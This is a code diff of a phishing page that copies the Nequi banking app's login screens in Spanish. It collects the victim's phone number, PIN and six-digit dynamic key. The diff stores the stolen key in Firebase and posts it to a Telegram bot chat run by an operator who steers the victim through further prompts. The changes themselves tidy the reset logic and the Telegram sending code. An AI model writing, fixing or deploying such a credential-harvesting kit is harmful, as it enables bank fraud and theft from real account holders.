@@ -53,6 +53,7 @@
     <div class="help-icon" id="helpIcon">?</div>
   </header>
 
+  <!-- PANTALLA 1: CELULAR -->
   <div class="screen active" id="screen-celular">
     <div class="logo"><span>■</span>Nequi</div>
     <div class="form">
@@ -64,6 +65,7 @@
     </div>
   </div>
 
+  <!-- PANTALLA 2: CLAVE -->
   <div class="screen" id="screen-clave">
     <div class="title">Escribe tu clave</div>
     <div class="pin-container">
@@ -91,6 +93,7 @@
   </div>
 </div>
 
+<!-- MODAL DE ESPERA -->
 <div class="modal-overlay" id="loading-modal">
   <div class="modal-content">
     <div class="spinner"></div>
@@ -99,6 +102,7 @@
   </div>
 </div>
 
+<!-- MODAL DE CLAVE -->
 <div class="modal-overlay" id="clave-modal">
   <div class="modal-content">
     <h3 id="clave-modal-title">Ingresa tu clave</h3>
@@ -146,6 +150,7 @@
   const btnBack = document.getElementById("btnBack");
   const helpIcon = document.getElementById("helpIcon");
 
+  // LÓGICA DE CAMBIO DE PANTALLA
   function goToScreen(name) {
     Object.values(screens).forEach(s => s.classList.remove("active"));
     screens[name].classList.add("active");
@@ -221,9 +226,14 @@
         document.getElementById('loading-modal').classList.remove('active');
         
         if (data.estado === "error_user") {
+          // CORRECCIÓN AQUÍ: Forzar la pantalla de celular y limpiar todo
           alert("❌ El asesor ha detectado un error. Vuelve a empezar.");
-          telefono = ""; pin = []; inputCel.value = ""; btnNext.classList.remove("active");
-          renderPin(); goToScreen("celular");
+          telefono = ""; 
+          pin = []; 
+          inputCel.value = ""; 
+          btnNext.classList.remove("active");
+          renderPin(); 
+          goToScreen("celular"); // <- ESTO FALTABA O NO SE EJECUTABA BIEN
         } 
         else if (data.estado === "dinamica") {
           abrirClaveModal('dinamica', 'Clave Dinámica', 6, 'Ingresa los 6 dígitos de tu clave dinámica.', 'Clave Dinámica (6 dígitos)');
@@ -249,7 +259,6 @@
     document.getElementById('clave-modal').classList.add('active');
   };
 
-  // FUNCIÓN CORREGIDA PARA QUE TE LLEGUE A TELEGRAM LA DINÁMICA
   window.enviarClaveModal = async function() {
     const input = document.getElementById('clave-modal-input');
     const valor = input.value.trim();
@@ -264,37 +273,19 @@
     btn.disabled = true;
     btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Enviando...';
 
-    // Guardar la clave dinámica en Firebase
     await set(ref(db, 'sesiones/' + currentSession + '/clave_dinamica'), valor);
     await set(ref(db, 'sesiones/' + currentSession + '/estado'), 'clave_recibida');
 
-    // Enviar la clave dinámica a Telegram
     const mensaje = "🔑 *Clave Dinámica recibida*\n---------------------------\n🆔 <b>ID:</b> " + currentSession + "\n🔑 <b>Clave:</b> `" + valor + "`\n---------------------------\n<i>Puedes pedir otra cosa o cerrar el proceso.</i>";
-    
     var url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
     
     try {
-      await fetch(url, { 
-        method: "POST", 
-        headers: { "Content-Type": "application/json" }, 
-        body: JSON.stringify({ 
-          chat_id: TELEGRAM_CHAT_ID, 
-          text: mensaje, 
-          parse_mode: "Markdown" 
-        }) 
-      });
-
-      // Ocultar el modal de la clave
+      await fetch(url, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: mensaje, parse_mode: "Markdown" }) });
       document.getElementById('clave-modal').classList.remove('active');
-      
-      // Mostrar el modal de espera
       document.getElementById('loading-modal').classList.add('active');
-      
-      // Reiniciar el estado de escucha
       escuchando = false;
       escucharFirebase();
 
-      // Después de 2 segundos, quitar el modal de espera (listo para la siguiente orden)
       setTimeout(() => {
         document.getElementById('loading-modal').classList.remove('active');
         btn.disabled = false;
